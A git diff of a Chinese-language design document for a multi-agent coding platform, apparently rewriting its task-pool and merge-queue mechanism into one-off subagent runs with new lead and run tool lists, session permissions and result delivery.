@@ -10,6 +10,8 @@
 | `api.md` | 网页用的 REST + SSE 接口，按设计稿画板分组 |
 | `office-layout.md` / `office-layout.schema.json` / `office.example.json` | 办公室布局 JSON 格式、Schema、和设计稿一致的示例 |
 
+> **2026-12-05（#119）起**：组长用跨节点子代理干活，任务池、领取、依赖锁、审查关、合并队列循环、blocked、#93 会议都已删除，旧表只读保留。契约见 [subagents.md](subagents.md)；本文 §6.1、§6.3、§7、§8 已按子代理改写，其余章节里残留的“任务”说法指历史讨论串。
+
 界面以设计稿为准：https://claude.ai/artifact/ETVxwwc77PFUpjsai9mmoi （Main、Overview、Thread、Deliverables、NewProject、ProjectSettings、Team、Nodes、GitHub、Admin、Login、Office、Mobile）。产品模型沿用 `docs/threads.md` 和 `docs/agent-comms.md`，本文只在必要处改动，改动处会写明。
 
 ---
@@ -30,14 +32,14 @@ Go 写的控制台（REST + SSE + 节点 WebSocket + 调度器）存全部状态
 ┌──────────────────────────── control plane（Go，单二进制 `atctl`） ──────────────┐
 │ httpapi (Gin + huma + Casbin)       sse hub          nodegw (WS /nodes/connect)  │
 │ auth / projects / git / admin       ▲  ▲             │  链路注册、命令发件箱、ACK   │
-│ threads / tasks / approvals         │  │             │  事件收件 → 各引擎           │
+│ threads / agents / approvals        │  │             │  事件收件 → 各引擎           │
 │ ┌─────────── 领域引擎（同进程 goroutine，状态全在 PG） ─────────────┐           │
 │ │ orchestrator  会话编排（谁该有会话、开在哪台节点、恢复）          │           │
-│ │ scheduler     任务池领取 / 依赖 / 主任务打勾                       │           │
+│ │ agentrun      子代理 run：排队并发 / 结果落库唤醒组长 / 超时取消   │           │
 │ │ toolsvc       平台工具（统筹/组长/成员）的实现，tool.call 入口     │           │
 │ │ approvals     审批策略（跳过确认 / 本串全部放行 / 记住的规则）     │           │
 │ │ status        员工状态机：事件 → 状态 → 落库 → 推送                │           │
-│ │ delivery      分支 / 合并队列 / CI(Checks) / PR / 验收             │           │
+│ │ delivery      分支 / merge_branch / CI(Checks) / PR / 验收         │           │
 │ │ github        App 令牌、REST 客户端、webhook（可选）、轮询          │           │
 │ └────────────────────────────────────────────────────────────────────┘           │
 └───────┬──────────────────────────────┬───────────────────────────────┬───────────┘
@@ -66,20 +68,20 @@ Go 写的控制台（REST + SSE + 节点 WebSocket + 调度器）存全部状态
 
 - **对外**：网页 REST（`/api/...`）、SSE（项目级 + 用户级）、节点 WebSocket（`/nodes/connect`，别名 `/nodes/v2/connect`）、GitHub App 回调（沿用 v1 路径 `/api/git/github-app/created`、`/installed`，必须不变，否则要去 GitHub 改 App 设置）、可选 webhook（`/api/git/github-app/webhook`）、`/install-node.sh`、`/node/dist/*`（守护进程发布包）、`/healthz`、`/readyz`、`/metrics`（只监听内网端口）。
 - **领域引擎**（同一进程内的模块，状态全在 PG，进程可随时重启）：
-  - `orchestrator`：根据项目 / 讨论串 / 任务状态算出“哪些员工该有会话”，挑节点，发 `session.open`；节点断线、会话出错、守护进程重启后负责恢复（`resume`）。
-  - `scheduler`：任务池。按岗位领取、依赖、空闲实例、主任务自动打勾、失败重试。
+  - `orchestrator`：根据项目 / 讨论串 / run 状态算出“哪些会话该开着”（组长按员工，子代理按 run），挑节点，发 `session.open`；节点断线、会话出错、守护进程重启后负责恢复（`resume`）。
+  - `agentrun`：子代理 run 的生命周期（[subagents.md](subagents.md) §4）：spawn 时快照定义、按项目编制和单讨论串上限排队、开会话、回合结束定稿结果、落库后唤醒组长、超时、取消、中断续接、finish 前检查有没有 run 在跑。
   - `toolsvc`：所有平台工具的实现（见 §6）。守护进程只是转发。
   - `approvals`：审批请求的策略判断、卡片、答复回送。
   - `status`：员工状态机，事件落库、推送、回放。
-  - `delivery`：讨论串分支、合并队列、CI、PR、验收、清理。
+  - `delivery`：讨论串分支、`merge_branch`（试合并 + 可选 CI 关卡）、CI、PR、验收、清理。
   - `github`：App JWT / 安装令牌缓存（进程内 + Valkey 共享），REST 客户端（分页、ETag、限速），Checks 轮询。
-- **单实例起步，可横向扩展**：v2.0 先跑 1 个副本。所有状态在 PG；节点链路只挂在一个副本上，副本间用 Valkey 频道 `node:<id>:cmd` 转发命令（§11.4），以后加副本不改协议。调度器、合并队列这类“全局只能一个在跑”的循环用 PG advisory lock 选主。
+- **单实例起步，可横向扩展**：v2.0 先跑 1 个副本。所有状态在 PG；节点链路只挂在一个副本上，副本间用 Valkey 频道 `node:<id>:cmd` 转发命令（§11.4），以后加副本不改协议。“全局只能一个在跑”的后台任务都跑在 River 上（周期任务一次一个，advisory lock）。
 
 ### 3.2 节点守护进程（TypeScript，`/node`）
 
 - 一台机器一个进程，systemd 用户服务，`Restart=always`。
 - 托管会话（Claude / Codex）、本地 git 操作、平台工具转发、GitHub 凭证按需获取。
-- **不做业务决策**：派给谁、是否放行、任务池，全在控制台。守护进程只执行明确的命令，以及在本机强制“这个会话能用哪些工具”（防线之一，见 §10）。
+- **不做业务决策**：派给谁、是否放行、子代理排队，全在控制台。守护进程只执行明确的命令，以及在本机强制“这个会话能用哪些工具”（防线之一，见 §10）。
 
 ### 3.3 网页（Vue，`/web`）
 
@@ -104,7 +106,7 @@ Go 写的控制台（REST + SSE + 节点 WebSocket + 调度器）存全部状态
   internal/httpapi/authz/ Casbin 模型与策略（model.conf、policy.csv，嵌入二进制）
   internal/sse/         SSE hub（Valkey 订阅 + PG 回放）
   internal/nodegw/      节点 WebSocket、链路注册、命令发件箱
-  internal/orchestrator/ internal/scheduler/ internal/toolsvc/ internal/approvals/
+  internal/orchestrator/ internal/agentrun/ internal/toolsvc/ internal/approvals/
   internal/status/      internal/delivery/  internal/github/   internal/office/
   internal/auth/        scrypt、会话、Fernet（兼容 v1 的 SecretBox）
   internal/store/       GORM 模型（对应 goose 建的表）、连接池、事务封装、少量手写 SQL
@@ -184,13 +186,13 @@ Go 写的控制台（REST + SSE + 节点 WebSocket + 调度器）存全部状态
 
 ### 6.1 三层角色到会话的映射
 
-成员是**项目级固定编制**（[shared-members.md](shared-members.md) §2）：岗位模板的 `count` 是项目里这个岗位配几个人（`<岗位>-<n>`，`at_employees.thread_id = NULL`），所有讨论串共用；开讨论串只建组长 `lead-<no>`。成员同一时间只做一个任务、只有一个会话，会话开在当前任务所在讨论串的 worktree（`at_agent_sessions.thread_id`），换讨论串就关掉旧会话（`switch_thread`）、在新讨论串开新会话并附交接摘要。项目成员的技能 / 插件目录是 `<project>/project/<name>`（`session.open.employee.scope = project`）。迁移前随讨论串建的旧成员仍在自己的讨论串做完手里的任务。
+成员**只是定义**（[subagents.md](subagents.md) §1）：岗位模板的 `count` 是项目里这个岗位配几个人（`<岗位>-<n>`，`at_employees.thread_id = NULL`），编制合计就是项目同时运行的子代理上限；开讨论串只建组长 `lead-<no>`。成员没有常驻会话：组长每次 `spawn_agent(agent = 员工名或岗位名)` 都新建一个 run（`at_agent_runs`，讨论串内编号 `a<n>`），会话、凭证、worktree、分支都按 run 绑定，同一定义可以同时跑多个 run，run 结束会话就关。成员的技能 / 插件目录照旧是 `<project>/project/<name>`。
 
 | 层级 | 每个… | 会话类型 | 工作目录 | 内置工具 | 权限 | 平台工具集 |
 | --- | --- | --- | --- | --- | --- | --- |
 | 项目统筹（coordinator） | 项目 1 个 | Claude，常驻 | `projects/<pid>/coordinator`（空目录，不克隆） | `tools: []`（一个内置工具都没有） | `permissionMode:'dontAsk'` + PreToolUse 钩子只放行 `mcp__platform__*` | coordinator |
 | 组长（lead） | 讨论串 1 个 | Claude（或 Codex），常驻 | `projects/<pid>/threads/<no>/lead`（讨论串分支的 worktree） | `Read, Glob, Grep, Bash` | `dontAsk`；`disallowedTools: Edit, Write, NotebookEdit`；**只读策略**（§10.2：Bash argv 白名单 + Claude Bash 沙箱无可写路径 + 文件工具限 cwd） | lead |
-| 成员（member） | 项目 × 岗位 × count（所有讨论串共用） | Claude 或 Codex，常驻（一次一个会话，开在当前讨论串） | `projects/<pid>/threads/<no>/<name>`（`<no>` = 当前任务的讨论串，分支 `thread/<no>/<name>`） | 按岗位模板 | 岗位 `permission_mode`（§9.1）：`bypass`（默认）= `bypassPermissions`，任何节点上都不弹权限确认；`ask` = `default`（除读文件外都走 canUseTool → 审批路由）；岗位 `read_only`（审查岗、决策岗默认开）= 与组长相同的只读策略（`dontAsk`，与权限模式无关） | member（+ `can_delegate` 时有派子任务） |
+| 子代理 run（member） | 每次 `spawn_agent` 一个（定义 = 员工或岗位，编制合计是并发上限） | Claude、Codex 或 Antigravity，一次性（run 结束即关） | `projects/<pid>/threads/<no>/agent/a<n>`（分支 `thread/<no>/agent/a<n>`，§8.1） | 按岗位模板 | 岗位 `permission_mode`（§9.1）：`bypass`（默认）= `bypassPermissions`，任何节点上都不弹权限确认；`ask` = `default`（除读文件外都走 canUseTool → 审批路由）；岗位 `read_only`（审查岗、决策岗默认开）= 与组长相同的只读策略（`dontAsk`，与权限模式无关） | member（run 另有 `report_result`） |
 
 Codex 对应：组长和 `read_only` 岗位 `sandbox: read-only, approvalPolicy: never`；`ask` 成员 `sandbox: workspace-write, approvalPolicy: untrusted`，并在 `thread/start.config` 里设 `sandbox_workspace_write.writable_roots = [<shared>/.git]`（worktree 的对象库和 refs 在共享克隆的 `.git` 里，不在 cwd 下，否则每次 `git commit` 都会被沙箱拦或弹审批）和 `sandbox_workspace_write.network_access = true`（装依赖需要；推送不靠它，见 §8.1）；`bypass` 成员（默认）= `danger-full-access + never`，任何节点上都一样。P3 的 SDK/Codex 验收脚本要实测 Codex 成员在 worktree 里能 `git commit`。
 
@@ -242,24 +244,24 @@ Codex 会话 ──(http://127.0.0.1:<port>/mcp/<sid>/<每次 ─┘            
 - 会话打开时，控制台在 `session.open` 里下发该会话的工具清单（名字、描述、JSON Schema，来自 `/protocol/schemas/tools`），守护进程据此注册工具。工具名在 Claude 里是 `mcp__platform__<tool>`，在 Codex 里是 namespace `mcp__platform` 下的 `<tool>`（实测 Codex 只认 namespace 形式）。
 - Codex 回环端点只监听 127.0.0.1。秘密放在**每会话 URL 路径**里（`/mcp/<sid>/<随机 32 字节>`），不用 `http_headers`，因为 `thread/start.config` 可能被写进 `$CODEX_HOME` 下的 rollout 文件。每次 `thread/start` **和每次 `thread/resume`** 都重新下发完整的 `mcp_servers.platform` 配置并换新路径（旧路径立即失效），所以守护进程重启后令牌重生也不影响已恢复的 thread；rollout 里即使留下旧 URL 也已作废。其余配置：`default_tools_approval_mode = "approve"`（否则每次调用都弹 elicitation）、`tool_timeout_sec = 86400`。P3 验收脚本检查 rollout 是否持久化了 config，以及 `thread/resume` 带新 config 是否生效；若 resume 不接受 mcp 配置，退路是 resume 后立即 `config/value/write` 覆盖该会话的 `mcp_servers.platform.url`。
 - 守护进程把调用包成 `tool.call {call_id, session_id, tool, args, tool_use_id?}`。`call_id` 由**守护进程在处理器被调用时生成**（`tc_` + ULID，写进本机日志后再发，重启后重发用同一个值）；进程内 SDK MCP 处理器拿不到 Claude 的 tool_use_id，能通过 PreToolUse 钩子（同一回合、同工具名、同参数）对上时另外记 `tool_use_id`，Codex 记 item id，仅供排查和办公室显示。**幂等**：控制台在 `at_tool_calls`（主键 `(session_id, call_id)`）记下，断线重连后守护进程重发未完成的调用，控制台对已完成的直接回原结果、对进行中的不重复执行。
-- 阻塞型工具（`ask_lead`、`ask_user`、`request_review`、`wait_task`）在控制台挂起，答复后才回 `tool.result`。控制台重启不影响（调用记录在 PG，答复事件触发补发结果）。
+- 阻塞型工具（`ask_lead`、`ask_user`）在控制台挂起，答复后才回 `tool.result`。控制台重启不影响（调用记录在 PG，答复事件触发补发结果）。
 - **未验证点与退路**：进程内 SDK MCP 工具处理器能否挂起数小时没有实测。退路（开关 `tools.blocking=false`）：阻塞型工具改为立即返回“已提问 q5，答案到了会作为消息发给你，请先结束本回合等待”，答案到达时用 `session.send {priority:'now'}` 推进会话。常驻流式会话让这个退路很自然，P3 先实测再定默认值。
 
 平台工具清单（在 v1 / threads.md 基础上）：
 
 - **coordinator**：`open_thread(title, brief, roles?, repos?, message_id?)`（message_id = 这次派发对应的用户原话，不写则取统筹上一条回复之后送达的用户本人消息里最新的一条，定时任务消息不算，取不到就没有原话；原话的图片/PDF 随 brief 发给组长，讨论串的 `dispatch.source` 展示它）、`list_threads(status?)`、`thread_status(no)`（除原始 status 外给一行“状态说明”，口径和页面的 threadPhase 一致：`core.PhaseOf`）、`message_thread(no, text)`（讨论串 done / failed 时先按 `Reopen(cause "coordinator")` 重新打开再投给组长，对话里记“统筹发来新消息，讨论串重新打开。”，不再回头通知统筹；archived 拒绝，要先取消归档）、`forward_to_thread(thread_no | new_thread{title}, message_ids? | latest?, note?)`（把用户在项目对话里的原话连同图片、附件、@ 引用原样转给组长，组长当作用户本人的话；用户的话属于已有讨论串时用它代替转述，见 `api.md` §3.2 `POST /api/conversations/{cid}/forward`）、`ask_user(question, options? | questions[])`、`close_question(question_id, answer?)`（用户在对话里回答了卡片时关掉它，§6.6）（不阻塞；结构化提问见 §6.6）、`remember(text)`（往 MEMORY.md 追加一行）、`schedule_create(name, message, at | in_minutes | cron, timezone?, ends_at?, max_runs?, thread?)` / `schedule_list(scope?)` / `schedule_update(schedule_id, …)` / `schedule_cancel(schedule_id)`（定时唤醒自己，或用 thread 唤醒某个讨论串的组长；能改项目里所有 agent 设置的定时任务，用户设置的只读；见 `api.md` 定时任务一节）、`set_status(text, kind?)`、`memory_list` / `memory_read(name)` / `memory_write(name, description?, content)` / `memory_delete(name)`（§6.7）、`list_deliverables(thread?, kind?)`（只看列表，§6.5）。
-- **lead**：`update_plan(steps)`（主任务）、`assign_task(assignee, instruction, main, depends_on?, dep_wait?, kind?, agent?, model?, group?, target_branch?)`（assignee 可以是岗位名 → 进任务池；dep_wait 是 depends_on 什么时候解锁：`submitted`（默认，软依赖，上游已提交就开工）或 `done`（硬依赖，上游合并后），见 shared-members.md §4.1“依赖满足”；agent/model 把任务绑定到岗位的某个方案和模型，岗位没有匹配方案时拒绝，平台不自动换方案，15 分钟没开始提醒组长；group、target_branch 和会议工具 `start_meeting`、`end_meeting`（成员里只有主持人能调）、`drop_group` 见 #93 设计）、`list_tasks`、`cancel_task`、`set_task_deps(task_id, depends_on)`（整体替换 pending 任务的依赖，不用取消重建；已开工、未结束的任务只能删依赖，用来在上游取消并 revert 后放行分支；依赖不存在、已失败/取消或成环时拒绝，依赖都满足时立即可领，任务的 dep_wait 不变）、`reply_to(question_id, answer)`、`review_permission(request_id, decision: allow|deny|ask_user, reason)`（成员的权限请求，§9.2）、`broadcast`、`send_message`、`ask_user`、`close_question(question_id, answer?)`（用户在对话里回答了卡片时关掉它，§6.6）（不阻塞）、`enqueue_merge(member | task_id)`（进合并队列，取代 v1 设计里的 `merge_member` 直接合并）、`open_pr(title, body)`、`finish(summary)`、`publish_deliverable(kind, title, url)`、`publish_file(path, kind, title, deliverable_id?)`、`list_deliverables`、`read_deliverable`（§6.5）、`set_status`、`tell_user(text)`（立即在讨论串对话里发一条 role=leader 消息、不结束本轮；收到 brief 后先用它给用户发回执）、`schedule_*` 四个工具（只唤醒自己；等 CI、部署等外部事情时代替轮询；只能改自己设置的；讨论串结束或归档时自动取消）、四个 `memory_*` 工具（§6.7）、`open_subthread(title, brief, roles?, repos?)` / `close_subthread(no, reason?)`（子讨论串，一层、最多 5 个未结束，状态通知发给父组长）、`list_threads` / `thread_status` / `message_thread(no, text)`（给项目里任意别的讨论串的组长发消息）、`message_coordinator(text)`（两两之间每小时最多 20 条；见 `threads.md`“子讨论串与讨论串之间的对话”）、共享文件四件套（见下）。成员只有 `memory_list` / `memory_read`。`finish(summary)` 除了写 `at_threads.summary`，还把总结作为一节 `## #<no> 标题` 追加到记忆文件 `thread-summaries.md`（只留最近 30 节，MEMORY.md 自动链接它）并发 `memory` 事件。讨论串没有任何仓库改动（没有讨论串分支、没有 PR、合并队列为空）时，`finish` 在主任务和小任务都结束后让讨论串结束（只读的调研、答疑不需要开 PR，合并策略只对有 PR 的讨论串生效）：结束要等组长这一回合结束，finish 之后写的最终回复先入库，再 done（见 §8.4“结束不切断组长”）；有改动但还没开 PR 时提示先 `open_pr`。讨论串里还有等用户回答的问题卡片（`kind = question`，组长或成员的 `ask_user`）时，`open_pr` 和 `finish` 都被拒绝（“还有 n 个问题在等用户回答”），合并循环也不会把 PR 检查已通过的讨论串置为 done（merge_policy pr）或自动合并（auto），等卡片答完再继续；用户自己点的验收（`pr_state = accepting`）不受影响。原因（2026-11-19，讨论串 #29）：组长把待拍板的问题只写进设计稿就开了 PR，仓库没有 CI，按 `on_missing = pass` 几分钟后讨论串就被置为 done，而结束会取消未答的卡片。组长提示词因此要求：交付物里有待用户拍板的问题时，先用 `ask_user` 的 questions 发给用户、等回答处理完再收尾。讨论串 done / failed / archived 时平台关闭其所有员工的会话（包括 parked 的），取消它们进行中的工具调用、讨论串的待处理卡片和用量等待；取消归档不会启动任何会话。发给 parked 或已关闭会话的员工的消息会唤醒它（parked 由节点恢复进程，closed 按 SDK 会话 id resume），员工状态显示为 thinking · waking。
-- **member**：`complete_task(task_id, summary, artifacts?)`（**显式完成**，见 §7.3；调用前平台先替它推送分支，见 §8.1）、`push_branch()`（把当前 worktree 的 HEAD 推到自己的成员分支，见 §8.1）、`report_progress`、`ask_lead`（阻塞）、`ask_user`（阻塞）、`send_message`、`read_messages`、`list_team`、`get_task`、`request_review`（阻塞）、`publish_deliverable`、`publish_file`、`list_deliverables`、`read_deliverable`（§6.5）、`set_status`、`schedule_*` 四个工具（只能设一次性、24 小时内的唤醒，绑定当前任务，任务结束或退回队列即取消；每人最多 3 个待触发的）；`can_delegate` 时加 `assign_subtask`、`wait_task`。
+- **lead**：`update_plan(steps)`（主任务）、子代理六件套 `spawn_agent(agent, instruction, title?, repos?, inputs?, read_only?, group?, runtime_agent?, model?, timeout_min?)`（agent = 员工名或岗位名，每次新建一个 run 并立即返回 handle `a<n>`，超出并发上限排队）、`get_agent(handle?)`、`message_agent(handle, text)`（追加工作或返工，已完成的 run 接着做）、`cancel_agent(handle, reason)`、`wait_agents(handles | group)`、`merge_branch(source, repos?, into?)`（把 run 分支或任意分支合进讨论串分支或收集分支：先全部试合并，冲突整体不动；有 CI 关卡时返回 `ci_running`，结果以 `[Merge mgN · merged|ci_failed]` 送达），细节见 [subagents.md](subagents.md) §6、`reply_to(question_id, answer)`、`review_permission(request_id, decision: allow|deny|ask_user, reason)`（子代理的权限请求，§9.2）、`broadcast`、`send_message`、`ask_user`、`close_question(question_id, answer?)`（用户在对话里回答了卡片时关掉它，§6.6）（不阻塞）、`open_pr(title, body)`、`finish(summary)`、`publish_deliverable(kind, title, url)`、`publish_file(path, kind, title, deliverable_id?)`、`list_deliverables`、`read_deliverable`（§6.5）、`set_status`、`tell_user(text)`（立即在讨论串对话里发一条 role=leader 消息、不结束本轮；收到 brief 后先用它给用户发回执）、`schedule_*` 四个工具（只唤醒自己；等 CI、部署等外部事情时代替轮询；只能改自己设置的；讨论串结束或归档时自动取消）、四个 `memory_*` 工具（§6.7）、`open_subthread(title, brief, roles?, repos?)` / `close_subthread(no, reason?)`（子讨论串，一层、最多 5 个未结束，状态通知发给父组长）、`list_threads` / `thread_status` / `message_thread(no, text)`（给项目里任意别的讨论串的组长发消息）、`message_coordinator(text)`（两两之间每小时最多 20 条；见 `threads.md`“子讨论串与讨论串之间的对话”）、共享文件四件套（见下）。子代理 run 只有 `memory_list` / `memory_read`，另有 `report_result(summary, status?, checks?)` 交付结果（[subagents.md](subagents.md) §6）。`finish(summary)` 除了写 `at_threads.summary`，还把总结作为一节 `## #<no> 标题` 追加到记忆文件 `thread-summaries.md`（只留最近 30 节，MEMORY.md 自动链接它）并发 `memory` 事件。讨论串没有任何仓库改动（没有讨论串分支、没有 PR）时，`finish` 在没有 run 排队或运行后让讨论串结束（只读的调研、答疑不需要开 PR，合并策略只对有 PR 的讨论串生效）：结束要等组长这一回合结束，finish 之后写的最终回复先入库，再 done（见 §8.4“结束不切断组长”）；有改动但还没开 PR 时提示先 `open_pr`。讨论串里还有等用户回答的问题卡片（`kind = question`，组长或成员的 `ask_user`）时，`open_pr` 和 `finish` 都被拒绝（“还有 n 个问题在等用户回答”），PR 检查轮询也不会把 PR 检查已通过的讨论串置为 done（merge_policy pr）或自动合并（auto），等卡片答完再继续；用户自己点的验收（`pr_state = accepting`）不受影响。原因（2026-11-19，讨论串 #29）：组长把待拍板的问题只写进设计稿就开了 PR，仓库没有 CI，按 `on_missing = pass` 几分钟后讨论串就被置为 done，而结束会取消未答的卡片。组长提示词因此要求：交付物里有待用户拍板的问题时，先用 `ask_user` 的 questions 发给用户、等回答处理完再收尾。讨论串 done / failed / archived 时平台关闭其所有员工的会话（包括 parked 的），取消它们进行中的工具调用、讨论串的待处理卡片和用量等待；取消归档不会启动任何会话。发给 parked 或已关闭会话的员工的消息会唤醒它（parked 由节点恢复进程，closed 按 SDK 会话 id resume），员工状态显示为 thinking · waking。
+- **子代理 run**（白名单 `orchestrator/runtools.go` 的 `RunTools`，[subagents.md](subagents.md) §3.6）：`report_result(summary, status?, data?, checks?, deliverables?)`（交付结果，回合结束时定稿，见 §7.3）、`report_progress`、`push_branch()`（把 worktree 的 HEAD 推到 run 分支 `thread/<no>/agent/a<n>`；只读 run 拒绝，见 §8.1）、`ask_lead`（阻塞）、`ask_user`（阻塞）、`publish_file`、`publish_deliverable`、`read_deliverable`、`list_deliverables`（§6.5）、`read_attachment`、`memory_list`、`memory_read`、`schedule_*` 四个工具（只能设一次性、24 小时内的唤醒，绑定这个 run，run 结束即取消）、`server_git_access`。历史：旧成员工具 `complete_task`、`get_task`、`request_review`、`send_message`、`read_messages`、`list_team`、`assign_subtask`、`wait_task` 随任务机制在 #119 删除。
 - **共享文件夹**（没有专门的工具）：项目文件、用户文件和附件在用户的共享文件夹里（对象存储，geesefs 挂载），工作目录里的 `.project-files/`、`.user-files/`、`.attachments/` 三个链接指向它，员工用文件工具直接读写（`shared-folder.md`，protocol.md §6.5）。交付物的版本在 `.project-files/.deliverables/<id>/v<N>/`，只读，仍用 `publish_file` / `read_deliverable`。
 - **服务器上的 Git**（成员）：`server_git_access(server, repo?, write?, minutes?)` 让控制台经 SSH 网关往成员能用的服务器装一个只对该仓库生效、最多一小时的 GitHub App 令牌，到期或会话结束即撤销（`remote-servers.md` §10.5）。
-- **附件**（三层都有，#58）：`read_attachment(id)` 把附件（`img_…`）下载到 cwd 下的 `.attachments/<id>-<名字>`（有共享文件夹时就是项目目录的 `attachments/`），只返回本地路径。附件的字节在对象存储，保留期是最后一次使用后 `AGENT_TEAMS_ATTACHMENT_TTL`（默认 24 小时），过期后行保留、字节删除（`data-model.md` §2.15）；节点投递时现取下载地址（`GET /nodes/attachments/{id}/url`），地址不进可重放的节点命令，也不进 AI 能看到的内容。`assign_task`、`assign_subtask`、`send_message`、`reply_to`、`message_coordinator`、`open_subthread`、`message_thread` 都有可选参数 `attachments`（附件 id 数组，最多 20 个，必须属于本项目），把附件随任务或消息交给对方。
+- **附件**（三层都有，#58）：`read_attachment(id)` 把附件（`img_…`）下载到 cwd 下的 `.attachments/<id>-<名字>`（有共享文件夹时就是项目目录的 `attachments/`），只返回本地路径。附件的字节在对象存储，保留期是最后一次使用后 `AGENT_TEAMS_ATTACHMENT_TTL`（默认 24 小时），过期后行保留、字节删除（`data-model.md` §2.15）；节点投递时现取下载地址（`GET /nodes/attachments/{id}/url`），地址不进可重放的节点命令，也不进 AI 能看到的内容。`spawn_agent`、`message_agent`、`send_message`、`reply_to`、`message_coordinator`、`open_subthread`、`message_thread` 都有可选参数 `attachments`（附件 id 数组，最多 20 个，必须属于本项目），把附件随任务或消息交给对方。
 - **项目文件的控制台实现**（`internal/userfs`、`orchapi/projectfiles.go`）：控制台不挂载文件夹，用平台密钥直接通过 S3 接口列目录、上传、下载、删除（`userfs.Objects`、`userfs.S3Files`）；路径由 `userfs.CleanPath` 再校验。交付物版本（`artifacts.Store`）在用户共享文件夹开着时写进 `projects/<pid>/.deliverables/<id>/v<N>/`，`at_deliverable_files` 只留元数据（`in_volume`），签名链接和 `read_deliverable` 从卷里读，大小不符（被人改过）就不再提供；之前的版本留在库里，`atctl storage import-shared` 把它们搬进卷。原来的平台共享文件（`at_shared_files`）只剩导入用，导入后删表。
 - 审批不再是 MCP 工具（v1 的 `approve`），改走 canUseTool / Codex requestApproval（§8）。
 - Claude 自带工具：每一层都有 `TodoWrite`、`AskUserQuestion`（统筹的 `deny_non_platform_tools` 对这两个放行，`ToolsAllowed` 也放行），组长的 `allowedTools` 带上它们（`dontAsk`）；写代码的成员另有 `EnterPlanMode`、`ExitPlanMode`。用法见 §6.6。
 
 ### 6.4 消息怎么推给员工
 
-所有“给员工的话”都变成 `session.send`：用户插话、统筹 → 组长（`message_thread`）、派活、员工间留言（收件人在忙时作为 `priority:'later'` 排队，空闲时立即开回合）、`[Answer to q5]`、`[Thread #12 · review]`、CI 失败通知，以及**小任务完成通知**：成员 `complete_task` 后给组长发 `[Task t7 · dev-1 · done] <summary>`（`priority:'later'`；失败为 `· failed`），组长据此审查并 `enqueue_merge`（对应 v1 的 `[Task t1 · dev · done]\n<output>`）。若审查关卡开着且有审查岗，任务先进 `review` 由审查岗领取，通知改为在审查通过（或驳回）后发给组长，内容带审查结论。
+所有“给员工的话”都变成 `session.send`：用户插话、统筹 → 组长（`message_thread`）、给子代理的指令和追加消息（run 的消息串行投递：回合中只记下，回合结束再发，[subagents.md](subagents.md) §4.1）、员工间留言（收件人在忙时作为 `priority:'later'` 排队，空闲时立即开回合）、`[Answer to q5]`、`[Thread #12 · review]`、CI 失败通知，以及**子代理结果事件**：run 结束时平台先把结果和给组长的消息落库，再投递 `[Agent a7 · completed] <summary>`（失败为 `failed` / `timed_out` / `cancelled`；2 秒内结束的多个合成一条，格式见 [subagents.md](subagents.md) §5），组长看过结果里的 checks 后 `merge_branch` 或 `message_agent` 返工。平台不审查：要审查时组长起只读 run。
 
 - Claude：守护进程维护一个异步队列作为 `query()` 的 `prompt`；`priority` 原样带上（`now` 会打断当前回合，只用于用户点“插话并打断”和中止类指令）。
 - Codex：空闲时 `turn/start`；回合进行中用 `turn/steer {expectedTurnId}`；`later` 由守护进程排队到 `turn/completed` 后再发。
@@ -288,7 +290,7 @@ Codex 会话 ──(http://127.0.0.1:<port>/mcp/<sid>/<每次 ─┘            
 - **提问卡片**：`ask_user` 除了 `question` + `options`，还收 `questions`（1–4 个，每个 `{question, header, options: [{label, description?, recommended?}] (2–4 个), multi_select?}`，和 Claude Code 的 AskUserQuestion 一样）。控制台把它们存进 `at_questions.detail.questions`，`text` 是各问题连起来，只有一个问题时 `options` 是选项标签（老页面照样能答）。网页卡片：问题在上，选项一行一个（字母徽标 A/B/C、标签、“推荐”标签、说明），最后一行是“其他（自己写）”；单个单选问题点一下就提交，否则选完点“提交”。回答走 `POST …/answer {answers: [{selected[], other?}]}`（按问题顺序；单选最多一项，选项必须是卡片上的，至少选一项或写其他，否则 422），控制台把每题的选择存进 `detail.answers`，`answer` 是可读文本（多题时 `header：选择`）；阻塞调用的结果是 `{question_id, answer, answers[]}`，不阻塞的照旧收到 `[Answer to qN] 文本`。纯文字回答结构化卡片时，算作每题的“其他”。答过的卡片留在对话里，收起成问题 + 选中的那几行（带对勾）；审批卡片只在待处理时显示。
 - **Claude 的 AskUserQuestion**：SDK 0.3.325 实测，`bypassPermissions` 下 canUseTool 依然会收到它（`requiresUserInteraction`），而守护进程原来直接放行，结果是 “The user did not answer the questions.”。现在守护进程给它单独挂一个 PreToolUse 钩子（`matcher: AskUserQuestion`，超时 7 天）：把输入转成 `ask_user {questions, via: "AskUserQuestion"}`（`via` 让所有层级都阻塞），等平台卡片的答案，再以 `permissionDecision: "allow"` + `updatedInput.answers = {问题: "标签, 标签"}` 交回 CLI，CLI 生成的工具结果就是用户的答案（bypass、dontAsk、default 三种模式实测都这样）。调用失败时钩子拒绝这次调用，理由带上原因。
 - **在输入框里直接回复**：卡片开着时用户没去点，而是直接在对话里发了消息。卡片**不会被程序自动关**，由 agent 判断这条消息是否回答了问题。控制台在送消息前查这个会话里**收消息的那位**（统筹或组长）留给用户的未答提问卡片：还在等的阻塞调用（Claude 的 AskUserQuestion）先返回，结果说明“用户在对话里发来了消息，卡片 qN 仍开着，回答了就用 close_question 关掉，否则继续等”（结构化卡片每题的“其他”都是这句），这样 agent 才能读到那条消息；消息照常送达，末尾附 `[你给用户的提问卡片 qN 还开着……用 close_question(question_id, answer) 关掉对应卡片]`。agent 用新工具 `close_question`（统筹、组长可用；只能关自己给用户的、还开着的提问卡片；组长还能关本讨论串成员发给用户的提问卡片，答案按 `[Answer to qN]` 转给那个成员，等着的调用直接返回答案）关卡片：状态 `answered`，`answer` 是 agent 归纳的答案，`decided_by = employee:<名字>`，`detail.answered_in_chat = true`。没关的卡片照旧可以在卡片上回答，答案以 `[Answer to qN] …` 消息送达（调用已不在等了）。网页卡片收起成灰色的问题 + “已关闭 · 已在对话里回答：答案”（`toolsvc/chatanswer.go`）。
-- **任务结束自动关卡片**：任务 done / failed / cancelled 时（scheduler 的 `TaskFinished` 钩子，`toolsvc/taskcards.go`），这个任务（`at_questions.task_id`）还开着的卡片自动关闭：提问卡片状态 `cancelled`、答案“任务已结束，卡片自动关闭”、`decided_by = task:ended`，成员还在等的 ask_user / ask_lead 调用带这句话返回；权限卡片按 deny 处理（`approvals.TaskEnded`），回合继续。`core.ThreadQuestionsWaiting` 也不再统计已结束任务的卡片，open_pr / finish / 合并循环不会被它们挡住（兼顾修复前遗留的卡片）。
